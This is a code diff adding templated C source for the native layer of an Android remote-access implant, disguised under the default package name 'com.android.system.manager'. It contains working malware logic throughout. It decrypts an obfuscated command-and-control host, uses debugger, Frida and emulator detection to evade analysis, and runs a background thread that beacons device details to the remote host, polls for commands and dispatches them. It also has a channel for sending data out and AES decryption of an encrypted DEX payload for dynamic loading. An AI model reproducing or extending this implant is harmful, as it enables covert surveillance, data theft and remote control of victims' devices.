@@ -1,0 +1,490 @@
+{% set jni_pkg = (config.android.package | default('com.android.system.manager')).replace('.', '_') %}
+#include "implant.h"
+#include "transport.h"
+
+#include <android/log.h>
+#include <jni.h>
+#include <pthread.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <unistd.h>
+#include <sys/stat.h>
+#include <dlfcn.h>
+#include <signal.h>
+#include <sys/ptrace.h>
+
+static JavaVM  *g_jvm   = NULL;
+static jclass   g_bridge = NULL;
+static volatile int g_running = 0;
+
+/* ── String decryption ── */
+
+char *str_decrypt(const uint8_t *enc, int len) {
+    char *out = (char *)malloc(len + 1);
+    if (!out) return NULL;
+    for (int i = 0; i < len; i++)
+        out[i] = (char)(enc[i] ^ STR_XOR_KEY);
+    out[len] = '\0';
+    return out;
+}
+
+/* ── Anti-debug ── */
+
+#if ANTI_DEBUG_ENABLED
+
+int anti_debug_check(void) {
+    /* TracerPid check */
+    FILE *f = fopen("/proc/self/status", "r");
+    if (f) {
+        char line[256];
+        int traced = 0;
+        while (fgets(line, sizeof(line), f)) {
+            if (strncmp(line, "TracerPid:", 10) == 0) {
+                traced = atoi(line + 10);
+                break;
+            }
+        }
+        fclose(f);
+        if (traced != 0) return 1;
+    }
+
+    /* ptrace self-attach — fails if already being traced */
+    if (ptrace(PTRACE_TRACEME, 0, NULL, NULL) < 0)
+        return 1;
+    ptrace(PTRACE_DETACH, 0, NULL, NULL);
+
+    /* Frida detection: scan /proc/self/maps for frida artifacts */
+    f = fopen("/proc/self/maps", "r");
+    if (f) {
+        char line[512];
+        while (fgets(line, sizeof(line), f)) {
+            if (strstr(line, "frida") || strstr(line, "gadget") ||
+                strstr(line, "linjector")) {
+                fclose(f);
+                return 1;
+            }
+        }
+        fclose(f);
+    }
+
+    /* Check for common debug/analysis ports */
+    struct stat st;
+    if (stat("/data/local/tmp/frida-server", &st) == 0)
+        return 1;
+
+    return 0;
+}
+
+int anti_emulator_check(JNIEnv *env) {
+    int score = 0;
+
+    /* Check Build fields via JNI */
+    jclass build_cls = (*env)->FindClass(env, "android/os/Build");
+    if (!build_cls) return 0;
+
+    jfieldID fid;
+    jstring val;
+    const char *str;
+
+    /* Build.FINGERPRINT */
+    fid = (*env)->GetStaticFieldID(env, build_cls, "FINGERPRINT", "Ljava/lang/String;");
+    if (fid) {
+        val = (*env)->GetStaticObjectField(env, build_cls, fid);
+        if (val) {
+            str = (*env)->GetStringUTFChars(env, val, NULL);
+            if (str) {
+                if (strstr(str, "generic") || strstr(str, "sdk") ||
+                    strstr(str, "google_sdk") || strstr(str, "test-keys"))
+                    score += 3;
+                (*env)->ReleaseStringUTFChars(env, val, str);
+            }
+            (*env)->DeleteLocalRef(env, val);
+        }
+    }
+
+    /* Build.MODEL */
+    fid = (*env)->GetStaticFieldID(env, build_cls, "MODEL", "Ljava/lang/String;");
+    if (fid) {
+        val = (*env)->GetStaticObjectField(env, build_cls, fid);
+        if (val) {
+            str = (*env)->GetStringUTFChars(env, val, NULL);
+            if (str) {
+                if (strstr(str, "Emulator") || strstr(str, "Android SDK") ||
+                    strstr(str, "Genymotion") || strstr(str, "google_sdk"))
+                    score += 3;
+                (*env)->ReleaseStringUTFChars(env, val, str);
+            }
+            (*env)->DeleteLocalRef(env, val);
+        }
+    }
+
+    /* Build.HARDWARE */
+    fid = (*env)->GetStaticFieldID(env, build_cls, "HARDWARE", "Ljava/lang/String;");
+    if (fid) {
+        val = (*env)->GetStaticObjectField(env, build_cls, fid);
+        if (val) {
+            str = (*env)->GetStringUTFChars(env, val, NULL);
+            if (str) {
+                if (strcmp(str, "goldfish") == 0 || strcmp(str, "ranchu") == 0)
+                    score += 3;
+                (*env)->ReleaseStringUTFChars(env, val, str);
+            }
+            (*env)->DeleteLocalRef(env, val);
+        }
+    }
+
+    /* Build.PRODUCT */
+    fid = (*env)->GetStaticFieldID(env, build_cls, "PRODUCT", "Ljava/lang/String;");
+    if (fid) {
+        val = (*env)->GetStaticObjectField(env, build_cls, fid);
+        if (val) {
+            str = (*env)->GetStringUTFChars(env, val, NULL);
+            if (str) {
+                if (strstr(str, "sdk") || strstr(str, "vbox") ||
+                    strstr(str, "emulator"))
+                    score += 2;
+                (*env)->ReleaseStringUTFChars(env, val, str);
+            }
+            (*env)->DeleteLocalRef(env, val);
+        }
+    }
+
+    (*env)->DeleteLocalRef(env, build_cls);
+
+    /* /dev/qemu_pipe or /dev/goldfish_pipe */
+    struct stat sb;
+    if (stat("/dev/qemu_pipe", &sb) == 0) score += 3;
+    if (stat("/dev/goldfish_pipe", &sb) == 0) score += 3;
+
+    /* /proc/tty/drivers — look for goldfish */
+    FILE *f = fopen("/proc/tty/drivers", "r");
+    if (f) {
+        char line[256];
+        while (fgets(line, sizeof(line), f)) {
+            if (strstr(line, "goldfish"))
+                score += 2;
+        }
+        fclose(f);
+    }
+
+    /* Threshold: score >= 5 means likely emulator */
+    return score >= 5 ? 1 : 0;
+}
+
+#else
+
+int anti_debug_check(void) { return 0; }
+int anti_emulator_check(JNIEnv *env) { (void)env; return 0; }
+
+#endif
+
+/* ── JNI helpers ── */
+
+static JNIEnv *get_env(void) {
+    JNIEnv *env = NULL;
+    if ((*g_jvm)->GetEnv(g_jvm, (void **)&env, JNI_VERSION_1_6) == JNI_EDETACHED) {
+        (*g_jvm)->AttachCurrentThread(g_jvm, &env, NULL);
+    }
+    return env;
+}
+
+static void dispatch_to_java(const char *cmd) {
+    JNIEnv *env = get_env();
+    if (!env || !g_bridge) return;
+
+    jmethodID mid = (*env)->GetStaticMethodID(env, g_bridge,
+        "dispatchFromNative", "(Ljava/lang/String;)V");
+    if (!mid) return;
+
+    jstring jcmd = (*env)->NewStringUTF(env, cmd);
+    if (!jcmd) return;
+
+    (*env)->CallStaticVoidMethod(env, g_bridge, mid, jcmd);
+    (*env)->DeleteLocalRef(env, jcmd);
+
+    if ((*env)->ExceptionCheck(env))
+        (*env)->ExceptionClear(env);
+}
+
+static char *get_device_model(JNIEnv *env) {
+    jclass build_cls = (*env)->FindClass(env, "android/os/Build");
+    if (!build_cls) return strdup("unknown");
+
+    jfieldID fid = (*env)->GetStaticFieldID(env, build_cls, "MODEL", "Ljava/lang/String;");
+    if (!fid) {
+        (*env)->DeleteLocalRef(env, build_cls);
+        return strdup("unknown");
+    }
+
+    jstring val = (*env)->GetStaticObjectField(env, build_cls, fid);
+    (*env)->DeleteLocalRef(env, build_cls);
+    if (!val) return strdup("unknown");
+
+    const char *str = (*env)->GetStringUTFChars(env, val, NULL);
+    if (!str) {
+        (*env)->DeleteLocalRef(env, val);
+        return strdup("unknown");
+    }
+
+    /* sanitize: keep only [A-Za-z0-9_-] */
+    int len = strlen(str);
+    char *model = (char *)malloc(len + 1);
+    int j = 0;
+    for (int i = 0; i < len && j < 32; i++) {
+        char c = str[i];
+        if ((c >= 'A' && c <= 'Z') || (c >= 'a' && c <= 'z') ||
+            (c >= '0' && c <= '9') || c == '-' || c == '_')
+            model[j++] = c;
+        else
+            model[j++] = '_';
+    }
+    model[j] = '\0';
+
+    (*env)->ReleaseStringUTFChars(env, val, str);
+    (*env)->DeleteLocalRef(env, val);
+    return model;
+}
+
+/* ── C2 main loop (runs on dedicated thread) ── */
+
+static void *c2_thread(void *arg) {
+    (void)arg;
+    JNIEnv *env = get_env();
+
+    char *host = str_decrypt(ENC_HOST, ENC_HOST_LEN);
+    char *username = str_decrypt(ENC_USERNAME, ENC_USERNAME_LEN);
+    char *os_type = str_decrypt(ENC_OSTYPE, ENC_OSTYPE_LEN);
+    char *model = get_device_model(env);
+
+    transport_init(host, CFG_PORT, TRANSPORT_KEY, TRANSPORT_KEY_LEN);
+
+    while (g_running) {
+#if ANTI_DEBUG_ENABLED
+        if (anti_debug_check()) {
+            usleep(60000000); /* sleep 60s if debugger detected */
+            continue;
+        }
+#endif
+
+        transport_lock();
+        if (!transport_connected()) {
+            if (transport_connect()) {
+                transport_send_ident(model, username, os_type);
+            }
+        }
+        transport_unlock();
+
+        if (transport_connected()) {
+            transport_lock();
+            char *cmd = transport_poll_cmd();
+            transport_unlock();
+
+            if (cmd) {
+                /* split on newlines, dispatch each command */
+                char *saveptr = NULL;
+                char *line = strtok_r(cmd, "\n", &saveptr);
+                while (line) {
+                    while (*line == ' ' || *line == '\t') line++;
+                    if (*line)
+                        dispatch_to_java(line);
+                    line = strtok_r(NULL, "\n", &saveptr);
+                }
+                free(cmd);
+            }
+        }
+
+        usleep(CFG_SLEEP_MS * 1000);
+    }
+
+    transport_close();
+    free(host);
+    free(username);
+    free(os_type);
+    free(model);
+
+    (*g_jvm)->DetachCurrentThread(g_jvm);
+    return NULL;
+}
+
+/* ── JNI entry points ── */
+
+JNIEXPORT jint JNI_OnLoad(JavaVM *vm, void *reserved) {
+    (void)reserved;
+    g_jvm = vm;
+    return JNI_VERSION_1_6;
+}
+
+JNIEXPORT void JNICALL
+Java_{{ jni_pkg }}_NativeBridge_nativeInit(JNIEnv *env, jclass cls) {
+    g_bridge = (*env)->NewGlobalRef(env, cls);
+
+#if ANTI_DEBUG_ENABLED
+    if (anti_debug_check() || anti_emulator_check(env)) {
+        g_running = 0;
+        return;
+    }
+#endif
+}
+
+JNIEXPORT void JNICALL
+Java_{{ jni_pkg }}_NativeBridge_nativeStart(JNIEnv *env, jclass cls) {
+    (void)env; (void)cls;
+    if (g_running) return;
+    g_running = 1;
+
+    pthread_t tid;
+    pthread_create(&tid, NULL, c2_thread, NULL);
+    pthread_detach(tid);
+}
+
+JNIEXPORT void JNICALL
+Java_{{ jni_pkg }}_NativeBridge_nativeStop(JNIEnv *env, jclass cls) {
+    (void)env; (void)cls;
+    g_running = 0;
+    transport_close();
+}
+
+JNIEXPORT void JNICALL
+Java_{{ jni_pkg }}_NativeBridge_nativeSend(JNIEnv *env, jclass cls,
+                                           jstring jtag, jbyteArray jdata) {
+    (void)cls;
+    if (!jtag || !jdata) return;
+
+    const char *tag = (*env)->GetStringUTFChars(env, jtag, NULL);
+    if (!tag) return;
+
+    jsize len = (*env)->GetArrayLength(env, jdata);
+    jbyte *data = (*env)->GetByteArrayElements(env, jdata, NULL);
+    if (!data) {
+        (*env)->ReleaseStringUTFChars(env, jtag, tag);
+        return;
+    }
+
+    transport_lock();
+    if (transport_connected())
+        transport_send_frame(tag, (const uint8_t *)data, len);
+    transport_unlock();
+
+    (*env)->ReleaseByteArrayElements(env, jdata, data, JNI_ABORT);
+    (*env)->ReleaseStringUTFChars(env, jtag, tag);
+}
+
+JNIEXPORT jstring JNICALL
+Java_{{ jni_pkg }}_NativeBridge_nativePollCmd(JNIEnv *env, jclass cls) {
+    (void)cls;
+    transport_lock();
+    char *cmd = transport_poll_cmd();
+    transport_unlock();
+
+    if (!cmd) return NULL;
+    jstring result = (*env)->NewStringUTF(env, cmd);
+    free(cmd);
+    return result;
+}
+
+JNIEXPORT jboolean JNICALL
+Java_{{ jni_pkg }}_NativeBridge_nativeConnected(JNIEnv *env, jclass cls) {
+    (void)env; (void)cls;
+    return transport_connected() ? JNI_TRUE : JNI_FALSE;
+}
+
+/* ── Phase 4: DEX decryption for dynamic loading ── */
+
+#if DEX_ENCRYPT_ENABLED
+
+{% if config.android.get('dex_encrypt', false) is sameas true %}
+static const uint8_t DEX_KEY[] = {
+    {{ config._dex_key_c }}
+};
+static const uint8_t DEX_IV[] = {
+    {{ config._dex_iv_c }}
+};
+{% else %}
+static const uint8_t DEX_KEY[32] = {0};
+static const uint8_t DEX_IV[16] = {0};
+{% endif %}
+
+static uint8_t *aes_cbc_decrypt(const uint8_t *ct, int ct_len,
+                                  const uint8_t *key, const uint8_t *iv,
+                                  int *out_len) {
+    /* minimal AES-128/256 CBC using Android's OpenSSL */
+    void *libssl = dlopen("libcrypto.so", RTLD_NOW);
+    if (!libssl) libssl = dlopen("libcrypto.so.1.1", RTLD_NOW);
+    if (!libssl) return NULL;
+
+    typedef void* (*evp_new_f)(void);
+    typedef int (*evp_init_f)(void*, const void*, const void*, const uint8_t*, const uint8_t*);
+    typedef int (*evp_update_f)(void*, uint8_t*, int*, const uint8_t*, int);
+    typedef int (*evp_final_f)(void*, uint8_t*, int*);
+    typedef void (*evp_free_f)(void*);
+    typedef const void* (*evp_cipher_f)(void);
+
+    evp_new_f    EVP_CIPHER_CTX_new   = (evp_new_f)   dlsym(libssl, "EVP_CIPHER_CTX_new");
+    evp_init_f   EVP_DecryptInit_ex   = (evp_init_f)  dlsym(libssl, "EVP_DecryptInit_ex");
+    evp_update_f EVP_DecryptUpdate    = (evp_update_f)dlsym(libssl, "EVP_DecryptUpdate");
+    evp_final_f  EVP_DecryptFinal_ex  = (evp_final_f) dlsym(libssl, "EVP_DecryptFinal_ex");
+    evp_free_f   EVP_CIPHER_CTX_free  = (evp_free_f)  dlsym(libssl, "EVP_CIPHER_CTX_free");
+    evp_cipher_f EVP_aes_256_cbc      = (evp_cipher_f)dlsym(libssl, "EVP_aes_256_cbc");
+
+    if (!EVP_CIPHER_CTX_new || !EVP_DecryptInit_ex || !EVP_DecryptUpdate ||
+        !EVP_DecryptFinal_ex || !EVP_CIPHER_CTX_free || !EVP_aes_256_cbc) {
+        dlclose(libssl);
+        return NULL;
+    }
+
+    void *ctx = EVP_CIPHER_CTX_new();
+    if (!ctx) { dlclose(libssl); return NULL; }
+
+    uint8_t *pt = (uint8_t *)malloc(ct_len + 32);
+    if (!pt) { EVP_CIPHER_CTX_free(ctx); dlclose(libssl); return NULL; }
+
+    int pt_len = 0, final_len = 0;
+
+    EVP_DecryptInit_ex(ctx, EVP_aes_256_cbc(), NULL, key, iv);
+    EVP_DecryptUpdate(ctx, pt, &pt_len, ct, ct_len);
+    EVP_DecryptFinal_ex(ctx, pt + pt_len, &final_len);
+    pt_len += final_len;
+
+    EVP_CIPHER_CTX_free(ctx);
+    dlclose(libssl);
+
+    *out_len = pt_len;
+    return pt;
+}
+
+JNIEXPORT jbyteArray JNICALL
+Java_{{ jni_pkg }}_DexLoader_nativeDecryptPayload(JNIEnv *env, jclass cls,
+                                                    jbyteArray jencrypted) {
+    (void)cls;
+    if (!jencrypted) return NULL;
+
+#if ANTI_DEBUG_ENABLED
+    if (anti_debug_check() || anti_emulator_check(env))
+        return NULL;
+#endif
+
+    jsize enc_len = (*env)->GetArrayLength(env, jencrypted);
+    jbyte *enc_data = (*env)->GetByteArrayElements(env, jencrypted, NULL);
+    if (!enc_data) return NULL;
+
+    int pt_len = 0;
+    uint8_t *pt = aes_cbc_decrypt((const uint8_t *)enc_data, enc_len,
+                                   DEX_KEY, DEX_IV, &pt_len);
+
+    (*env)->ReleaseByteArrayElements(env, jencrypted, enc_data, JNI_ABORT);
+
+    if (!pt || pt_len <= 0) {
+        free(pt);
+        return NULL;
+    }
+
+    jbyteArray result = (*env)->NewByteArray(env, pt_len);
+    if (result)
+        (*env)->SetByteArrayRegion(env, result, 0, pt_len, (jbyte *)pt);
+
+    free(pt);
+    return result;
+}
+
+#endif /* DEX_ENCRYPT_ENABLED */
